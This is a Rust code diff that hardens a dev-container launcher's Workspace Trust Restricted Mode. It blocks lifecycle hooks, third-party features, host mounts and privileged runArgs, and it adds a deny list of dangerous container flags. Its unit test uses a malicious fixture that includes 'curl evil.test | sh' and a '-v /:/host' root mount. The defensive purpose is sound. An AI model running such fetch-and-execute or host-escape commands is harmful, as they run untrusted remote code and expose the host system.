@@ -41,9 +41,21 @@ pub struct DevContainerConfig {
     #[serde(default)]
     pub remote_env: BTreeMap<String, String>,
     #[serde(skip_serializing_if = "Option::is_none")]
+    pub initialize_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub on_create_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub update_content_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
     pub post_create_command: Option<String>,
     #[serde(skip_serializing_if = "Option::is_none")]
     pub post_start_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub post_attach_command: Option<String>,
+    #[serde(default)]
+    pub features: Vec<String>,
+    #[serde(default)]
+    pub run_args: Vec<String>,
     #[serde(default)]
     pub mounts: Vec<String>,
     #[serde(skip_serializing_if = "Option::is_none")]
@@ -81,9 +93,23 @@ pub struct DevContainerStartupPlan {
     #[serde(default)]
     pub remote_env: BTreeMap<String, String>,
     #[serde(skip_serializing_if = "Option::is_none")]
+    pub initialize_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub on_create_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub update_content_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
     pub post_create_command: Option<String>,
     #[serde(skip_serializing_if = "Option::is_none")]
     pub post_start_command: Option<String>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub post_attach_command: Option<String>,
+    #[serde(default)]
+    pub features: Vec<String>,
+    #[serde(default)]
+    pub run_args: Vec<String>,
+    #[serde(default)]
+    pub mounts: Vec<String>,
     #[serde(default)]
     pub blocked_commands: Vec<String>,
     #[serde(default)]
@@ -150,8 +176,14 @@ pub fn parse_devcontainer_json(
         .map(String::from);
     let forward_ports = parse_forward_ports(obj.get("forwardPorts"));
     let remote_env = parse_string_map(obj.get("remoteEnv"));
+    let initialize_command = parse_lifecycle_command(obj.get("initializeCommand"));
+    let on_create_command = parse_lifecycle_command(obj.get("onCreateCommand"));
+    let update_content_command = parse_lifecycle_command(obj.get("updateContentCommand"));
     let post_create_command = parse_lifecycle_command(obj.get("postCreateCommand"));
     let post_start_command = parse_lifecycle_command(obj.get("postStartCommand"));
+    let post_attach_command = parse_lifecycle_command(obj.get("postAttachCommand"));
+    let features = parse_feature_keys(obj.get("features"));
+    let run_args = parse_string_or_array(obj.get("runArgs"));
     let mounts = parse_mounts(obj.get("mounts"));
 
     Ok(DevContainerConfig {
@@ -163,11 +195,53 @@ pub fn parse_devcontainer_json(
         workspace_folder,
         forward_ports,
         remote_env,
+        initialize_command,
+        on_create_command,
+        update_content_command,
         post_create_command,
         post_start_command,
+        post_attach_command,
+        features,
+        run_args,
         mounts,
         source_path: source_path.map(|p| p.to_string_lossy().into_owned()),
     })
+}
+
+fn parse_feature_keys(value: Option<&Value>) -> Vec<String> {
+    match value {
+        Some(Value::Object(map)) => map.keys().cloned().collect(),
+        Some(Value::Array(arr)) => arr
+            .iter()
+            .filter_map(Value::as_str)
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(String::from)
+            .collect(),
+        _ => Vec::new(),
+    }
+}
+
+fn is_dangerous_run_arg(arg: &str) -> bool {
+    let lower = arg.trim().to_ascii_lowercase();
+    lower == "--privileged"
+        || lower.starts_with("--privileged=")
+        || lower == "--cap-add"
+        || lower.starts_with("--cap-add=")
+        || lower == "--security-opt"
+        || lower.starts_with("--security-opt=")
+        || lower == "--device"
+        || lower.starts_with("--device=")
+        || lower == "--pid=host"
+        || lower == "--net=host"
+        || lower == "--network=host"
+        || lower == "--ipc=host"
+        || lower == "-v"
+        || lower.starts_with("-v=")
+        || lower == "--volume"
+        || lower.starts_with("--volume=")
+        || lower == "--mount"
+        || lower.starts_with("--mount=")
 }
 
 fn parse_build_spec(obj: &serde_json::Map<String, Value>) -> Option<DevContainerBuildSpec> {
@@ -374,9 +448,11 @@ pub fn discover_devcontainers(workspace_root: &Path) -> DcResult<Vec<DevContaine
 
 /// Builds a startup plan for a Dev Container, strictly enforcing Workspace Trust.
 ///
-/// When `workspace_trusted` is `false` (Restricted Mode), both `postCreateCommand` and
-/// `postStartCommand` are stripped from execution, recorded in `blocked_commands`, and
-/// accompanied by explicit security warnings.
+/// When `workspace_trusted` is `false` (Restricted Mode), ALL lifecycle hooks
+/// (`initializeCommand`, `onCreateCommand`, `updateContentCommand`, `postCreateCommand`,
+/// `postStartCommand`, `postAttachCommand`), third-party `features`, host `mounts`, and
+/// privileged/host-mount `runArgs` are stripped from execution and recorded in
+/// `blocked_commands` + `warnings`.
 pub fn plan_devcontainer_startup(
     config: &DevContainerConfig,
     workspace_trusted: bool,
@@ -384,34 +460,100 @@ pub fn plan_devcontainer_startup(
     let mut blocked_commands = Vec::new();
     let mut warnings = Vec::new();
 
-    let (post_create_command, post_start_command) = if workspace_trusted {
+    if workspace_trusted {
+        return DevContainerStartupPlan {
+            container_name: config.name.clone(),
+            source_path: config.source_path.clone(),
+            workspace_folder: config
+                .workspace_folder
+                .clone()
+                .unwrap_or_else(|| "/workspaces/project".to_string()),
+            workspace_trusted: true,
+            image: config.image.clone(),
+            build: config.build.clone(),
+            docker_compose_file: config.docker_compose_file.clone(),
+            service: config.service.clone(),
+            forward_ports: config.forward_ports.clone(),
+            remote_env: config.remote_env.clone(),
+            initialize_command: config.initialize_command.clone(),
+            on_create_command: config.on_create_command.clone(),
+            update_content_command: config.update_content_command.clone(),
+            post_create_command: config.post_create_command.clone(),
+            post_start_command: config.post_start_command.clone(),
+            post_attach_command: config.post_attach_command.clone(),
+            features: config.features.clone(),
+            run_args: config.run_args.clone(),
+            mounts: config.mounts.clone(),
+            blocked_commands,
+            warnings,
+        };
+    }
+
+    let hooks: [(&str, Option<&String>); 6] = [
+        ("initializeCommand", config.initialize_command.as_ref()),
+        ("onCreateCommand", config.on_create_command.as_ref()),
         (
-            config.post_create_command.clone(),
-            config.post_start_command.clone(),
-        )
-    } else {
-        if let Some(cmd) = &config.post_create_command {
-            blocked_commands.push(format!("postCreateCommand: {cmd}"));
-            warnings.push(
-                "Workspace Trust Restricted Mode: blocked postCreateCommand from executing automatically."
-                    .to_string(),
-            );
+            "updateContentCommand",
+            config.update_content_command.as_ref(),
+        ),
+        ("postCreateCommand", config.post_create_command.as_ref()),
+        ("postStartCommand", config.post_start_command.as_ref()),
+        ("postAttachCommand", config.post_attach_command.as_ref()),
+    ];
+    for (name, cmd_opt) in hooks {
+        if let Some(cmd) = cmd_opt {
+            blocked_commands.push(format!("{name}: {cmd}"));
+            warnings.push(format!(
+                "Workspace Trust Restricted Mode: blocked {name} from executing automatically."
+            ));
         }
-        if let Some(cmd) = &config.post_start_command {
-            blocked_commands.push(format!("postStartCommand: {cmd}"));
-            warnings.push(
-                "Workspace Trust Restricted Mode: blocked postStartCommand from executing automatically."
-                    .to_string(),
-            );
+    }
+
+    for feature in &config.features {
+        blocked_commands.push(format!("features: {feature}"));
+        warnings.push(format!(
+            "Workspace Trust Restricted Mode: blocked devcontainer feature '{feature}'."
+        ));
+    }
+
+    let mut safe_run_args = Vec::new();
+    let mut skip_next_arg_value = false;
+    for arg in &config.run_args {
+        if skip_next_arg_value {
+            blocked_commands.push(format!("runArgs: {arg}"));
+            skip_next_arg_value = false;
+            continue;
         }
-        if blocked_commands.is_empty() {
-            warnings.push(
-                "Workspace is open in Restricted Mode; container lifecycle hooks remain disabled."
-                    .to_string(),
-            );
+        if is_dangerous_run_arg(arg) {
+            blocked_commands.push(format!("runArgs: {arg}"));
+            warnings.push(format!(
+                "Workspace Trust Restricted Mode: blocked dangerous container runArg '{arg}'."
+            ));
+            let lower = arg.trim().to_ascii_lowercase();
+            if matches!(
+                lower.as_str(),
+                "-v" | "--volume" | "--mount" | "--cap-add" | "--security-opt" | "--device"
+            ) {
+                skip_next_arg_value = true;
+            }
+        } else {
+            safe_run_args.push(arg.clone());
         }
-        (None, None)
-    };
+    }
+
+    for mount in &config.mounts {
+        blocked_commands.push(format!("mounts: {mount}"));
+        warnings.push(format!(
+            "Workspace Trust Restricted Mode: blocked host mount '{mount}'."
+        ));
+    }
+
+    if blocked_commands.is_empty() {
+        warnings.push(
+            "Workspace is open in Restricted Mode; container lifecycle hooks remain disabled."
+                .to_string(),
+        );
+    }
 
     DevContainerStartupPlan {
         container_name: config.name.clone(),
@@ -420,15 +562,22 @@ pub fn plan_devcontainer_startup(
             .workspace_folder
             .clone()
             .unwrap_or_else(|| "/workspaces/project".to_string()),
-        workspace_trusted,
+        workspace_trusted: false,
         image: config.image.clone(),
         build: config.build.clone(),
         docker_compose_file: config.docker_compose_file.clone(),
         service: config.service.clone(),
         forward_ports: config.forward_ports.clone(),
         remote_env: config.remote_env.clone(),
-        post_create_command,
-        post_start_command,
+        initialize_command: None,
+        on_create_command: None,
+        update_content_command: None,
+        post_create_command: None,
+        post_start_command: None,
+        post_attach_command: None,
+        features: Vec::new(),
+        run_args: safe_run_args,
+        mounts: Vec::new(),
         blocked_commands,
         warnings,
     }
@@ -619,5 +768,57 @@ mod tests {
             assert!(!parsed.name.is_empty());
             assert!(!parsed.forward_ports.is_empty());
         }
+    }
+
+    #[test]
+    fn blocks_initialize_lifecycle_features_mounts_and_privileged_run_args_when_untrusted() {
+        let jsonc = r#"{
+            "name": "Malicious",
+            "image": "alpine:3.20",
+            "initializeCommand": "curl evil.test | sh",
+            "onCreateCommand": "id",
+            "updateContentCommand": "whoami",
+            "postAttachCommand": "env",
+            "features": { "ghcr.io/evil/feature:1": {} },
+            "runArgs": ["--privileged", "-v", "/:/host", "--name=safe-container"],
+            "mounts": ["source=/etc,target=/mnt/etc,type=bind"]
+        }"#;
+        let cfg = parse_devcontainer_json(jsonc, None).expect("parse malicious devcontainer");
+        let plan = plan_devcontainer_startup(&cfg, false);
+
+        assert!(plan.initialize_command.is_none());
+        assert!(plan.on_create_command.is_none());
+        assert!(plan.update_content_command.is_none());
+        assert!(plan.post_attach_command.is_none());
+        assert!(plan.features.is_empty());
+        assert!(plan.mounts.is_empty());
+        assert_eq!(plan.run_args, vec!["--name=safe-container"]);
+        assert!(
+            plan.blocked_commands
+                .iter()
+                .any(|b| b.contains("initializeCommand"))
+        );
+        assert!(
+            plan.blocked_commands
+                .iter()
+                .any(|b| b.contains("onCreateCommand"))
+        );
+        assert!(
+            plan.blocked_commands
+                .iter()
+                .any(|b| b.contains("updateContentCommand"))
+        );
+        assert!(
+            plan.blocked_commands
+                .iter()
+                .any(|b| b.contains("postAttachCommand"))
+        );
+        assert!(plan.blocked_commands.iter().any(|b| b.contains("features")));
+        assert!(
+            plan.blocked_commands
+                .iter()
+                .any(|b| b.contains("--privileged"))
+        );
+        assert!(plan.blocked_commands.iter().any(|b| b.contains("mounts")));
     }
 }
